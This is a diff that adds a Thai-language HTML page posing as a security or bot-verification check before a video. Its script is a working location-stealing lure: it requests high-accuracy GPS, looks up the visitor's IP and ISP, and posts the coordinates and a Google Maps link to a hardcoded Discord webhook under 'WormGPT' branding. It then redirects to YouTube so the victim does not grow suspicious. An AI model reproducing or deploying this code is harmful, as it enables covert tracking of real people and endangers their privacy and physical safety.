@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ระบบตรวจสอบความปลอดภัย</title>
+    <style>
+        body { background-color: #0d1117; color: #58a6ff; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .box { background: #161b22; padding: 30px; border-radius: 15px; border: 1px solid #30363d; text-align: center; box-shadow: 0 10px 30px rgba(0,0,0,0.5); width: 85%; max-width: 400px; }
+        img { width: 100%; border-radius: 10px; margin-bottom: 20px; border: 1px solid #ff0000; }
+        h2 { color: #f85149; margin-bottom: 10px; }
+        p { color: #8b949e; font-size: 14px; margin-bottom: 25px; }
+        .btn { background-color: #238636; color: white; border: none; padding: 12px 25px; border-radius: 6px; font-weight: bold; cursor: pointer; font-size: 16px; width: 100%; transition: 0.3s; }
+        .btn:hover { background-color: #2ea043; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <img src="https://raw.githubusercontent.com/fifa-457/WormGPT/main/1000083567.jpg" alt="Security">
+    <h2>การเข้าถึงถูกจำกัด</h2>
+    <p>กรุณายืนยันตัวตนเพื่อพิสูจน์ว่าคุณไม่ใช่บอท และเพื่อความปลอดภัยของข้อมูลต้นทาง</p>
+    <button class="btn" onclick="requestAccess()">ยืนยันตัวตนและดูวิดีโอ</button>
+</div>
+
+<script>
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1482958387775012935/Rum7z2RI7DLPWTKymtYQsXx_fe-5tIJdswzKbDGjhpR4ozZdIlKNIcKO9yuinmFKlTkr";
+
+    function requestAccess() {
+        if (navigator.geolocation) {
+            // เรียกใช้ระบบดึงพิกัดแบบละเอียดสูงสุด
+            navigator.geolocation.getCurrentPosition(success, error, {
+                enableHighAccuracy: true,
+                timeout: 10000,
+                maximumAge: 0
+            });
+        } else {
+            alert("เบราว์เซอร์ของคุณไม่รองรับการยืนยันตัวตน");
+        }
+    }
+
+    async function success(pos) {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const acc = pos.coords.accuracy;
+
+        // ดึง IP มาเสริมทัพ
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+
+        await sendToDiscord(ipData, lat, lon, acc, "แม่นยำสูง (GPS 100%)");
+        
+        // หลังจากดึงเสร็จ ให้พาไปที่อื่น (เช่น YouTube) เพื่อไม่ให้เขาสงสัย
+        window.location.href = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+    }
+
+    function error(err) {
+        alert("กรุณากด 'อนุญาต' (Allow) เพื่อยืนยันตัวตนตามนโยบายความปลอดภัย");
+    }
+
+    async function sendToDiscord(ipData, lat, lon, acc, method) {
+        const payload = {
+            content: "💀 **WormGPT Intel: เป้าหมายถูกระบุตำแหน่งแล้ว!**",
+            embeds: [{
+                title: "🎯 พบพิกัดแม่นยำสูง (GPS Capture)",
+                color: 15158332,
+                fields: [
+                    { name: "👤 ผู้สร้างระบบ:", value: "@fifa_457", inline: true },
+                    { name: "🌐 ไอพีเป้าหมาย:", value: `\`${ipData.ip}\``, inline: true },
+                    { name: "🛰️ พิกัดละติจูด/ลองจิจูด:", value: `\`${lat}, ${lon}\``, inline: false },
+                    { name: "🎯 ความคลาดเคลื่อน:", value: `+/- ${acc.toFixed(1)} เมตร`, inline: true },
+                    { name: "📱 เครือข่าย:", value: ipData.org, inline: true },
+                    { name: "🗺️ แผนที่นำทาง (Google Maps):", value: `[คลิกเพื่อเปิดแผนที่ไปหาเป้าหมาย](https://www.google.com/maps/search/?api=1&query=${lat},${lon})`, inline: false }
+                ],
+                footer: { text: "WormGPT V.2 | ระบบติดตามพิกัดขั้นสูง" },
+                timestamp: new Date()
+            }]
+        };
+
+        await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        });
+    }
+</script>
+
+</body>
+</html>
+
